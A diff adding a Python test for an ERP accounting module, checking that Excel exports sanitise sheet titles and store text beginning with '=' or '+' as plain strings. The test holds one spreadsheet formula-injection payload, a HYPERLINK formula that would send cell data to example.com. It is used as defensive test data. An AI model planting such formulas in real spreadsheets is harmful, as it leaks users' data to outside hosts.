@@ -6,6 +6,8 @@ from openpyxl import load_workbook
 from pypdf import PdfReader
 
 from src.modules.erp.accounting.ledger import pdf, xlsx
+from src.modules.erp.common import xlsx_text
+from src.modules.erp.costing import reports as costing_reports
 from tests.erp.accounting.helpers import ACC, AccUser
 from tests.erp.accounting.ledger_helpers import BOOKS, REPORTS, url
 from tests.prod_helpers import TAX_IDS
@@ -98,3 +100,56 @@ def test_pdf_font_fallback():
     text = _pdf_text(content)
     assert "22099131" in text and "第 1 頁／共 1 頁" in text and "12,345" in text
     assert pdf.font_name("/nonexistent/font.ttc") == pdf.FALLBACK_FONT
+
+
+def test_xlsx_titles_and_formula_text(acc_owner: AccUser):
+    """工作表名稱含 `/` 等字元時仍能匯出（I1）；以 `=` 開頭的摘要與名稱存成純文字（I3）。"""
+    acc_owner.books(opening="2026-10-01")
+    customer = acc_owner.create_customer("A/B 貿易")
+    acc_owner.receivable(customer, 1200, date="2026-11-03")
+    formula = '=HYPERLINK("http://example.com/?"&A1,"好客商行")'
+    acc_owner.post_voucher("2026-11-05", [("cash", 300, 0), ("sales_revenue", 0, 300)], formula)
+    ar = acc_owner.acc_account_id("ar")
+    for path in (
+        url(
+            f"{ACC}/ar/statement",
+            party_kind="customer",
+            party_id=customer,
+            **{"from": "2026-11-01", "to": "2026-11-30"},
+        ),
+        url(
+            f"{BOOKS}/subsidiary",
+            account_id=ar,
+            party_kind="customer",
+            party_id=customer,
+            **{"from": "2026-11-01", "to": "2026-11-30"},
+        ),
+    ):
+        res = acc_owner.get(f"{path}&format=xlsx")
+        assert res.status_code == 200, (path, res.text)
+        book = load_workbook(io.BytesIO(res.content))
+        assert "/" not in book.active.title and len(book.active.title) <= 31
+        assert "A/B 貿易" in "".join(
+            str(c.value) for row in book.active.iter_rows() for c in row if c.value
+        )
+    assert (
+        xlsx_text.sheet_title("應收對帳單—A/B:[x]*?\\" + "長" * 40)
+        == ("應收對帳單—A_B__x____" + "長" * 31)[:31]
+    )
+
+    res = acc_owner.get(
+        url(f"{BOOKS}/journal", format="xlsx", **{"from": "2026-11-01", "to": "2026-11-30"})
+    )
+    assert res.status_code == 200
+    sheet = load_workbook(io.BytesIO(res.content)).active
+    cells = [c for row in sheet.iter_rows() for c in row if c.value == formula]
+    assert cells and all(c.data_type == "s" for c in cells)
+
+    # 庫存報表（子專案 2）的 Excel 用同一個防護
+    content = costing_reports.xlsx(["名稱"], [[formula], ["+886"], ["一般"]])
+    sheet = load_workbook(io.BytesIO(content)).active
+    assert [(c.value, c.data_type) for c in sheet["A"]][1:] == [
+        (formula, "s"),
+        ("+886", "s"),
+        ("一般", "s"),
+    ]
